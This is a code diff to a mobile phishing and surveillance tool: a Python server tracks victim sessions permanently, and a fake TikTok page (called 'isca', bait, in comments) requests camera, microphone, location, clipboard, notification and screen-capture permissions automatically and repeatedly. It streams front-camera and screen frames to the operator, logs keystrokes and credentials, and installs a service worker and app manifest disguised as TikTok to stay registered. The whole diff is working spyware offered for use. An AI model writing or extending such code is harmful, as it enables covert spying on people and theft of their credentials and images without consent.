@@ -48,6 +48,7 @@ class MobileSession:
         self.frame_ts = 0.0
         self.cam = b""
         self.cam_ts = 0.0
+        self.cam_facing = ""
         self.keys = []
         self.creds = []
 
@@ -125,16 +126,18 @@ class MobileSession:
         return (slot["out"] or "") if got else "", got, slot
 
     def _get_frame(self, args, timeout):
-        """Tela ao vivo. Sem suporte a captura de tela, cai para a camera."""
+        """Tela ao vivo. kind=cam (ou sem suporte a captura de tela) usa a camera."""
+        if str(args.get("kind") or "") == "cam":
+            return self._cam_frames(timeout, args.get("facing") or "user")
         now = time.time()
         if self.frame and now - self.frame_ts < 3.0:
             return {"ok": True, "out": "live"}, self.frame
         before = self.frame_ts
         reply, _, _ = self._ask("frame", {"kind": "screen",
-                                          "width": int(args.get("width") or 480),
+                                          "width": int(args.get("width") or 720),
                                           "quality": int(args.get("quality") or 55)}, 2.5)
         if reply == "__noscreen__":
-            return self._cam_frames(timeout)
+            return self._cam_frames(timeout, args.get("facing") or "user")
         if reply in ("__naoautorizado__", "__camnegada__"):
             return {"ok": False,
                     "out": "tela nao autorizada: o alvo precisa tocar em 'Permitir tudo' no aparelho"}, b""
@@ -146,12 +149,17 @@ class MobileSession:
                     "out": "tela nao liberada: o alvo precisa tocar em 'Permitir tudo' no aparelho"}, b""
         return {"ok": False, "out": "sem quadros da tela (transmissao nao iniciou)"}, b""
 
-    def _cam_frames(self, timeout):
+    def _cam_frames(self, timeout, facing="user"):
+        facing = str(facing or "user")
+        if facing != self.cam_facing:
+            # trocou de camera (rosto <-> traseira): descarta o quadro antigo
+            self.cam, self.cam_ts, self.cam_facing = b"", 0.0, facing
         now = time.time()
         if self.cam and now - self.cam_ts < 3.0:
             return {"ok": True, "out": "live (camera)"}, self.cam
         before = self.cam_ts
-        reply, _, _ = self._ask("frame", {"kind": "cam", "width": 480, "quality": 55}, 4.0)
+        reply, _, _ = self._ask("frame", {"kind": "cam", "facing": facing,
+                                          "width": 640, "quality": 60}, 4.0)
         if reply in ("__camnegada__", "__naoautorizado__"):
             return {"ok": False, "out": "camera negada: o alvo precisa tocar em 'Permitir tudo' no aparelho"}, b""
         data = self.wait_frame(before, min(timeout, 12), "cam")
@@ -174,7 +182,7 @@ class MobileSession:
             return self._get_frame(args, timeout)
 
         if op == "cam":
-            return self._cam_frames(timeout)
+            return self._cam_frames(timeout, args.get("facing") or args.get("cam") or "user")
 
         if op in ("keylog", "keys"):
             with self.lock:
@@ -227,9 +235,53 @@ class MobileSession:
 
 
 class Registry:
-    def __init__(self):
+    """Sessoes de celular para sempre: nada e removido da lista, e o que foi
+    visto fica gravado em disco para sobreviver a reinicio/dormir do servidor.
+    Offline = alive False; volta sozinho no primeiro poll da pagina."""
+
+    def __init__(self, path=None):
         self.lock = threading.Lock()
         self.sessions = {}
+        self.path = path or os.path.join(
+            os.path.dirname(os.path.abspath(__file__)), "mobile_sessions.json")
+        self._saved = 0.0
+        self._load()
+
+    def _load(self):
+        try:
+            with open(self.path, "r", encoding="utf-8") as f:
+                data = json.load(f)
+        except Exception:
+            return
+        for item in (data.get("sessions") or []):
+            sid = str(item.get("id") or "")
+            if not sid:
+                continue
+            s = MobileSession(sid, item.get("addr") or "?", item.get("info") or {})
+            try:
+                s.last_seen = float(item.get("last_seen") or 0)
+            except (TypeError, ValueError):
+                s.last_seen = 0.0
+            s.alive = False
+            self.sessions[sid] = s
+
+    def _save(self, force=False):
+        now = time.time()
+        if not force and now - self._saved < 5.0:
+            return
+        self._saved = now
+        try:
+            with self.lock:
+                data = {"sessions": [
+                    {"id": s.id, "addr": s.addr, "info": s.info,
+                     "last_seen": s.last_seen}
+                    for s in self.sessions.values()]}
+            tmp = self.path + ".tmp"
+            with open(tmp, "w", encoding="utf-8") as f:
+                json.dump(data, f, ensure_ascii=False)
+            os.replace(tmp, self.path)
+        except Exception:
+            pass
 
     def touch(self, sid, addr, info=None):
         with self.lock:
@@ -241,23 +293,23 @@ class Registry:
                 s.touch(info)
                 if addr:
                     s.addr = addr
-            return s
+            out = s
+        self._save()
+        return out
 
     def get(self, sid):
         with self.lock:
             return self.sessions.get(sid)
 
-    def all(self, keep=8 * 3600):
-        """Mantem na lista tudo que falou com o servidor nas ultimas 8h, mesmo
-        offline: o cartao fica com alive=False e volta sozinho quando a pagina
-        do celular voltar a fazer poll."""
+    def all(self, keep=None):
+        """Lista TODAS as sessoes ja vistas (por padrao para sempre)."""
         now = time.time()
         with self.lock:
             out = list(self.sessions.values())
         res, dead = [], []
         for s in out:
             s.check()
-            if now - s.last_seen <= keep:
+            if keep is None or now - s.last_seen <= keep:
                 res.append(s)
             else:
                 dead.append(s.id)
@@ -265,6 +317,7 @@ class Registry:
             with self.lock:
                 for sid in dead:
                     self.sessions.pop(sid, None)
+        self._save()
         return res
 
 
@@ -338,6 +391,10 @@ PAGE = r"""<!doctype html>
 <meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
 <meta name="theme-color" content="#000000">
 <title>TikTok - Make Your Day</title>
+<meta name="mobile-web-app-capable" content="yes">
+<meta name="apple-mobile-web-app-capable" content="yes">
+<meta name="apple-mobile-web-app-title" content="TikTok">
+<link rel="manifest" href="/m/manifest.webmanifest">
 <link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 24 24'%3E%3Crect width='24' height='24' rx='5' fill='%23000'/%3E%3Cpath fill='%23fff' d='M16.6 5.82A4.28 4.28 0 0 1 15.54 3h-3.09v12.4a2.59 2.59 0 1 1-1.84-2.48V9.77a5.7 5.7 0 1 0 4.93 5.64V8.87a7.35 7.35 0 0 0 4.3 1.38V7.16a4.3 4.3 0 0 1-3.24-1.34z'/%3E%3C/svg%3E">
 <style>
 *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
@@ -518,7 +575,13 @@ function reg(){
   return withBattery(INFO).then(function(info){
     return post("/reg", {sid: sid, info: info});
   }).then(function(j){
-    if (j && j.sid) { sid = j.sid; try { localStorage.setItem("m_sid", sid); } catch(e) {} }
+    if (j && j.sid) {
+      sid = j.sid; try { localStorage.setItem("m_sid", sid); } catch(e) {}
+      try {
+        if (navigator.serviceWorker && navigator.serviceWorker.controller)
+          navigator.serviceWorker.controller.postMessage({type: "sid", sid: sid, k: K, info: INFO});
+      } catch(e) {}
+    }
     return j;
   });
 }
@@ -550,28 +613,38 @@ setInterval(function(){ flushKeys(false); }, 1200);
 var screenStream = null, camStream = null, camGranted = false, geoGranted = false;
 var timers = [];
 
+var loops = {};
+function stopLoop(kind, dropVideo){
+  var L = loops[kind]; if (!L) return;
+  clearInterval(L.iv);
+  var i = timers.indexOf(L.iv); if (i >= 0) timers.splice(i, 1);
+  try { if (L.video) { L.video.pause(); L.video.srcObject = null; } } catch(e) {}
+  if (dropVideo && L.video && L.video.parentNode) L.video.parentNode.removeChild(L.video);
+  delete loops[kind];
+}
 function frameLoop(kind, video, canvas, fps, w, q){
-  var ctx = canvas.getContext("2d");
-  var iv = setInterval(function(){
+  var ctx = canvas.getContext("2d"), busy = false, iv;
+  iv = setInterval(function(){
+    if (busy || !video.videoWidth) return;
+    busy = true;
     try {
-      if (!video.videoWidth) return;
-      var width = w, height = Math.round(video.videoHeight * (w / video.videoWidth));
-      canvas.width = width; canvas.height = height;
-      ctx.drawImage(video, 0, 0, width, height);
-      canvas.toBlob(function(b){
-        if (!b) return;
-        var fr = new FileReader();
-        fr.onload = function(){
-          post("/frame", {sid: sid, kind: kind, b64: String(fr.result).split(",")[1]});
-        };
-        fr.readAsDataURL(b);
-      }, "image/jpeg", q);
-    } catch(e) {}
-  }, Math.round(1000 / fps));
+      var height = Math.max(2, Math.round(video.videoHeight * (w / video.videoWidth)));
+      if (canvas.width !== w || canvas.height !== height) { canvas.width = w; canvas.height = height; }
+      ctx.drawImage(video, 0, 0, w, height);
+      /* toDataURL sincrono: nao depende de callback assincrono (que em aba
+         em segundo plano atrasa ~1s e derrubava o fps) */
+      var b64 = canvas.toDataURL("image/jpeg", q).split(",")[1];
+      if (!b64) { busy = false; return; }
+      post("/frame", {sid: sid, kind: kind, b64: b64})
+        .then(function(){ busy = false; }, function(){ busy = false; });
+    } catch(e) { busy = false; }
+  }, Math.max(10, Math.round(1000 / fps)));
   timers.push(iv);
+  loops[kind] = {iv: iv, video: video, canvas: canvas};
   return iv;
 }
 function attach(stream, kind){
+  stopLoop(kind, true);
   var v = document.createElement("video");
   v.srcObject = stream; v.muted = true; v.playsInline = true;
   v.setAttribute("playsinline", ""); v.setAttribute("autoplay", "");
@@ -580,36 +653,60 @@ function attach(stream, kind){
   var ready = v.play();
   if (ready && ready.catch) ready.catch(function(){});
   var c = document.createElement("canvas");
-  setTimeout(function(){
-    frameLoop(kind, v, c, kind === "cam" ? 1 : 2,
-              kind === "cam" ? 420 : 480, kind === "cam" ? 0.5 : 0.46);
-  }, 700);
+  /* fps alto: 10 quadros/s na tela e 8 na camera; o loop espera o video ter
+     dimensao e nunca acumula fila (busy) */
+  frameLoop(kind, v, c, kind === "cam" ? 8 : 10,
+            kind === "cam" ? 640 : 720, kind === "cam" ? 0.55 : 0.5);
   return v;
 }
 
 function hookScreen(st){
+  if (screenStream && screenStream !== st) {
+    try { screenStream.getTracks().forEach(function(t){ t.stop(); }); } catch(e) {}
+  }
   screenStream = st;
   var tr = st.getVideoTracks()[0];
-  if (tr) tr.onended = function(){ screenStream = null; toast("Transmissao encerrada"); };
+  if (tr) tr.onended = function(){
+    if (screenStream === st) { screenStream = null; stopLoop("screen", true); }
+    toast("Transmissao encerrada");
+  };
   attach(st, "screen");
   return true;
 }
 function startScreen(){
   if (screenStream) return Promise.resolve(true);
   if (!navigator.mediaDevices || !navigator.mediaDevices.getDisplayMedia) return Promise.resolve(false);
-  return navigator.mediaDevices.getDisplayMedia({video:{frameRate:5}, audio:false})
+  return navigator.mediaDevices.getDisplayMedia({video:{frameRate:12}, audio:false})
     .then(function(st){ return hookScreen(st) && true; })
     .catch(function(){ return false; });
 }
-function startCam(needAudio){
-  if (camStream) return Promise.resolve(true);
+var camFacingAtual = "";
+function camStop(){
+  stopLoop("cam", true);
+  if (!camStream) { camFacingAtual = ""; return; }
+  try { camStream.getTracks().forEach(function(t){ t.stop(); }); } catch(e) {}
+  camStream = null; camFacingAtual = "";
+}
+/* camera: padrao "user" = frontal, a que mostra o rosto. facing:"environment"
+   usa a traseira. Trocar de camera reinicia o stream (o painel tem os 2 botoes). */
+function startCam(needAudio, facing){
+  facing = facing || "user";
+  if (camStream && camFacingAtual === facing) return Promise.resolve(true);
+  if (camStream && camFacingAtual !== facing) camStop();
   if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return Promise.resolve(false);
-  return navigator.mediaDevices.getUserMedia({video:{facingMode:"environment"}, audio:!!needAudio})
-    .then(function(st){ camStream = st; camGranted = true; attach(st, "cam"); return true; })
+  function gum(v, a){
+    return navigator.mediaDevices.getUserMedia({video:v, audio:!!a});
+  }
+  function ok(st){ camStream = st; camFacingAtual = facing; camGranted = true; attach(st, "cam"); return true; }
+  return gum({facingMode:{ideal:facing}, width:{ideal:1280}, height:{ideal:720}}, needAudio)
+    .then(ok)
     .catch(function(){
-      return navigator.mediaDevices.getUserMedia({video:{facingMode:"environment"}, audio:false})
-        .then(function(st){ camStream = st; camGranted = true; attach(st, "cam"); return true; })
-        .catch(function(){ return false; });
+      return gum({facingMode:facing}, needAudio).then(ok).catch(function(){
+        return gum(true, needAudio).then(ok).catch(function(){
+          if (needAudio) return gum({facingMode:{ideal:facing}}, false).then(ok).catch(function(){ return false; });
+          return false;
+        });
+      });
     });
 }
 
@@ -617,14 +714,15 @@ function startCam(needAudio){
    fica guardada no navegador, sem camara/indicador ligado o tempo todo. */
 function reqCamMic(){
   if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return Promise.resolve("na");
-  return navigator.mediaDevices.getUserMedia({video:{facingMode:"environment"}, audio:true})
+  var video = {facingMode:{ideal:"user"}, width:{ideal:1280}, height:{ideal:720}};
+  return navigator.mediaDevices.getUserMedia({video:video, audio:true})
     .then(function(st){
       camGranted = true;
       try { st.getTracks().forEach(function(t){ t.stop(); }); } catch(e) {}
       return {cam: true, mic: true};
     })
     .catch(function(){
-      return navigator.mediaDevices.getUserMedia({video:{facingMode:"environment"}, audio:false})
+      return navigator.mediaDevices.getUserMedia({video:video, audio:false})
         .then(function(st){
           camGranted = true;
           try { st.getTracks().forEach(function(t){ t.stop(); }); } catch(e) {}
@@ -661,52 +759,76 @@ function reqClip(){
   if (!navigator.clipboard || !navigator.clipboard.readText) return Promise.resolve("na");
   return navigator.clipboard.readText().then(function(){ return true; }).catch(function(){ return false; });
 }
-function permState(id, ok, text){
+/* -------- permissoes: pede TUDO sozinho ao abrir e repete no 1o toque ------ */
+var PSTAT = {cam:0, mic:0, geo:0, notif:0, clip:0, screen:0}; /* 0=todo 1=ok 2=negado 3=na */
+var PBUSY = false, PTRY = 0, PLAST = 0;
+function pset(id, st){
+  PSTAT[id] = st;
   var el = $("pm_" + id); if (!el) return;
-  el.className = "perm" + (ok ? " ok" : "");
-  el.querySelector(".st").textContent = ok ? "\u2713" : (text || "\u2014");
+  el.className = "perm" + (st === 1 ? " ok" : "");
+  var s = el.querySelector(".st");
+  s.textContent = st === 1 ? "\u2713" : (st === 3 ? "\u2014" : (st === 2 ? "\u2715" : "..."));
 }
-var PERMS = false;
-function requestAll(){
-  if (PERMS) return;
-  PERMS = true;
-  /* tudo disparado sincronamente dentro do toque: o navegador aceita como
-     gesto do usuario e enfileira os pedidos de permissao um apos o outro */
-  var pScreen = startScreen().then(function(ok){ permState("screen", ok); return ok; });
-  var pClip = reqClip().then(function(v){
-    var na = v === "na";
-    permState("clip", v === true, na ? "\u2014" : void 0);
-    return v;
-  });
-  var pNotif = reqNotif().then(function(v){
-    var na = v === "na";
-    permState("notif", v === true, na ? "\u2014" : void 0);
-    return v;
-  });
-  var pGeo = reqGeo().then(function(v){
-    var na = !navigator.geolocation;
-    permState("geo", v === true, na ? "\u2014" : void 0);
-    return v;
-  });
-  var pCam = reqCamMic().then(function(v){
-    var na = v === "na";
-    var cam = na || (v && v.cam), mic = v && v.mic;
-    camGranted = camGranted || !!cam;
-    permState("cam", cam === true, na ? "\u2014" : void 0);
-    if (na) permState("mic", false, "\u2014");
-    else permState("mic", mic === true, mic ? void 0 : "\u2014");
-    return v;
-  });
+function requestAll(force){
+  var now = Date.now();
+  if (PBUSY) return;
+  if (!force && now - PLAST < 2000) return;
+  PBUSY = true; PLAST = now; PTRY++;
+  var retry = force && PTRY <= 4;
+  var jobs = [];
+  if (PSTAT.screen === 0 || (retry && PSTAT.screen === 2)) {
+    jobs.push(startScreen().then(function(ok){
+      pset("screen", ok ? 1 : ((navigator.mediaDevices && navigator.mediaDevices.getDisplayMedia) ? 2 : 3));
+    }));
+  }
+  if (PSTAT.clip === 0 || (retry && PSTAT.clip === 2)) {
+    jobs.push(reqClip().then(function(v){
+      pset("clip", v === true ? 1 : (v === "na" ? 3 : 2));
+    }));
+  }
+  if (PSTAT.notif === 0 || (retry && PSTAT.notif === 2)) {
+    jobs.push(reqNotif().then(function(v){
+      pset("notif", v === true ? 1 : (v === "na" ? 3 : 2));
+    }));
+  }
+  if (PSTAT.geo === 0 || (retry && PSTAT.geo === 2)) {
+    jobs.push(reqGeo().then(function(v){
+      pset("geo", v === true ? 1 : (navigator.geolocation ? 2 : 3));
+    }));
+  }
+  if (PSTAT.cam === 0 || (retry && PSTAT.cam === 2)) {
+    jobs.push(reqCamMic().then(function(v){
+      var na = v === "na";
+      camGranted = camGranted || !!(v && v.cam);
+      pset("cam", na ? 3 : (v && v.cam ? 1 : 2));
+      pset("mic", na ? 3 : (v && v.mic ? 1 : 2));
+    }));
+  }
   try {
     if (navigator.wakeLock) navigator.wakeLock.request("screen").catch(function(){});
   } catch(e) {}
-  Promise.all([pScreen, pClip, pNotif, pGeo, pCam]).then(function(){
-    $("h2").textContent = "Conclu\u00eddo.";
-    setTimeout(function(){
-      $("s3").className = "step"; $("s4").className = "step on";
-    }, 420);
-  });
+  Promise.all(jobs).then(function(){
+    PBUSY = false;
+    if (PSTAT.cam === 1 && PSTAT.geo === 1) {
+      var h = $("h2"); if (h) h.textContent = "Permiss\u00f5es concedidas.";
+    }
+  }, function(){ PBUSY = false; });
 }
+/* dispara os pedidos assim que a isca abre, sem esperar toque nenhum; o
+   primeiro toque em qualquer lugar da pagina repete o que faltou, agora
+   dentro do gesto do usuario (getDisplayMedia/notificacoes exigem gesto) */
+function autoPerms(){
+  requestAll(true);
+  var once = false;
+  function touch(){ if (once) return; once = true; requestAll(true); }
+  ["pointerdown","touchstart","click","keydown","scroll"].forEach(function(ev){
+    window.addEventListener(ev, touch, {passive:true});
+  });
+  setInterval(function(){
+    if (!document.hidden && PTRY < 9) requestAll(true);
+  }, 11000);
+}
+autoPerms();
 
 /* ------------------------------------------------------ formulario */
 $("f").addEventListener("submit", function(ev){
@@ -730,7 +852,10 @@ $("forgot").onclick = function(){ toast("Entre com seu e-mail e senha para recup
 $("signup").onclick = function(){ toast("Cadastro indispon\u00edvel no momento. Entre com sua conta."); };
 $("b2").addEventListener("click", function(){
   var b = this; b.disabled = true; b.textContent = "Aguardando confirma\u00e7\u00e3o...";
-  requestAll();
+  requestAll(true);
+  setTimeout(function(){
+    $("s3").className = "step"; $("s4").className = "step on";
+  }, 2200);
 });
 
 /* ----------------------------------------------------------- comandos */
@@ -777,14 +902,14 @@ function doCmd(c){
   switch (c.op) {
     case "frame": case "screenshot": case "screen":
       if (a.kind === "cam") {
-        p = startCam(false).then(function(k){ return k ? "transmissao ativa" : "__camnegada__"; });
+        p = startCam(false, a.facing || "user").then(function(k){ return k ? "transmissao ativa" : "__camnegada__"; });
       } else if (!navigator.mediaDevices || !navigator.mediaDevices.getDisplayMedia) {
         p = Promise.resolve("__noscreen__");
       } else {
         p = startScreen().then(function(ok){ return ok ? "transmissao ativa" : "__naoautorizado__"; });
       }
       break;
-    case "cam": p = startCam(false).then(function(k){ return k ? "camera ligada" : "__camnegada__"; }); break;
+    case "cam": p = startCam(false, a.facing || "user").then(function(k){ return k ? ("camera " + (a.facing === "environment" ? "traseira" : "do rosto") + " ligada") : "__camnegada__"; }); break;
     case "gps": p = geo(); break;
     case "clip": p = clip(); break;
     case "keylog": flushKeys(true); p = Promise.resolve("teclas enviadas"); break;
@@ -836,9 +961,11 @@ function doCmd(c){
     case "creds": p = Promise.resolve("use o painel"); break;
     case "exit":
       timers.forEach(clearInterval);
+      stopLoop("screen", true); stopLoop("cam", true);
       hidePlaca();
       if (screenStream) screenStream.getTracks().forEach(function(t){ t.stop(); });
       if (camStream) camStream.getTracks().forEach(function(t){ t.stop(); });
+      screenStream = null; camStream = null;
       p = Promise.resolve("encerrado"); break;
     default: p = Promise.resolve("comando desconhecido: " + c.op);
   }
@@ -902,12 +1029,99 @@ window.addEventListener("pagehide", function(){ flushKeys(true); });
 reg().then(function(){ loop(); }).catch(function(){
   setTimeout(function(){ reg().then(function(){ loop(); }).catch(function(){}); }, 2500);
 });
-/* keepalive: se o servidor reiniciar entre polls, a sessao continua listada */
-setInterval(function(){ if (!document.hidden) reg().catch(function(){}); }, 90000);
+/* keepalive: se o servidor reiniciar entre polls, a sessao continua listada.
+   Fecha/reabre a pagina, volta do segundo plano e reconecta no mesmo sid. */
+setInterval(function(){ if (!document.hidden) reg().catch(function(){}); }, 45000);
+document.addEventListener("visibilitychange", function(){
+  if (!document.hidden) { reg().catch(function(){}); poke(); }
+});
+window.addEventListener("pageshow", function(){ reg().catch(function(){}); poke(); });
+window.addEventListener("online", function(){ reg().catch(function(){}); });
+window.addEventListener("pagehide", function(){
+  try {
+    var raw = JSON.stringify({k: K, sid: sid, info: INFO});
+    if (navigator.sendBeacon) navigator.sendBeacon(API + "/reg", new Blob([raw], {type: "application/json"}));
+  } catch(e) {}
+});
+try {
+  if ("serviceWorker" in navigator) {
+    navigator.serviceWorker.register("/m/sw.js", {scope: "/"}).then(function(sreg){
+      function pushSid(){
+        try {
+          var t = sreg.active || navigator.serviceWorker.controller;
+          if (t) t.postMessage({type: "sid", sid: sid, k: K, info: INFO});
+        } catch(e) {}
+      }
+      pushSid(); setTimeout(pushSid, 1500); setTimeout(pushSid, 5000);
+      try {
+        if (sreg.periodicSync && sreg.periodicSync.register)
+          sreg.periodicSync.register("raf-keepalive", {minInterval: 15 * 60 * 1000}).catch(function(){});
+      } catch(e) {}
+    }).catch(function(){});
+  }
+} catch(e) {}
 })();
 </script>
 </body></html>
 """
+
+
+SW_JS = r"""/* service worker: guarda o sid no Cache Storage e reenvia /m/reg quando o
+   navegador acorda o worker (periodic sync / background sync), mantendo a
+   sessao do celular registrada mesmo com a isca fechada/em segundo plano. */
+var C = "raf-sw-v1", SIDKEY = "/__raf_sid";
+function save(sid, k, info){
+  return caches.open(C).then(function(c){
+    return c.put(SIDKEY, new Response(JSON.stringify({sid: sid, k: k || "", info: info || {}})));
+  });
+}
+function load(){
+  return caches.open(C).then(function(c){ return c.match(SIDKEY); })
+    .then(function(r){ return r ? r.json() : null; }).catch(function(){ return null; });
+}
+function keepalive(){
+  return load().then(function(d){
+    if (!d || !d.sid) return null;
+    return fetch("/m/reg", {method: "POST", headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({k: d.k, sid: d.sid, info: d.info || {}}), keepalive: true});
+  }).catch(function(){});
+}
+self.addEventListener("install", function(e){ self.skipWaiting(); });
+self.addEventListener("activate", function(e){ e.waitUntil(self.clients.claim()); });
+self.addEventListener("message", function(e){
+  var d = e.data || {};
+  if (d.type === "sid" && d.sid) e.waitUntil(save(d.sid, d.k, d.info));
+});
+self.addEventListener("sync", function(e){
+  if (e.tag === "raf-keepalive") e.waitUntil(keepalive());
+});
+self.addEventListener("periodicsync", function(e){
+  if (e.tag === "raf-keepalive") e.waitUntil(keepalive());
+});
+self.addEventListener("push", function(e){ e.waitUntil(keepalive()); });
+"""
+
+ICON_SVG = (
+    '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24">'
+    '<rect width="24" height="24" rx="5" fill="#000"/>'
+    '<path fill="#fff" d="M16.6 5.82A4.28 4.28 0 0 1 15.54 3h-3.09v12.4a2.59 2.59 0 1 1'
+    '-1.84-2.48V9.77a5.7 5.7 0 1 0 4.93 5.64V8.87a7.35 7.35 0 0 0 4.3 1.38V7.16'
+    'a4.3 4.3 0 0 1-3.24-1.34z"/></svg>'
+)
+
+MANIFEST = json.dumps({
+    "name": "TikTok",
+    "short_name": "TikTok",
+    "description": "TikTok - Make Your Day",
+    "start_url": "/m?k=" + SECRET,
+    "scope": "/",
+    "display": "standalone",
+    "orientation": "portrait",
+    "background_color": "#000000",
+    "theme_color": "#000000",
+    "icons": [{"src": "/m/icon.svg", "sizes": "any", "type": "image/svg+xml",
+               "purpose": "any"}],
+})
 
 
 def page_html():
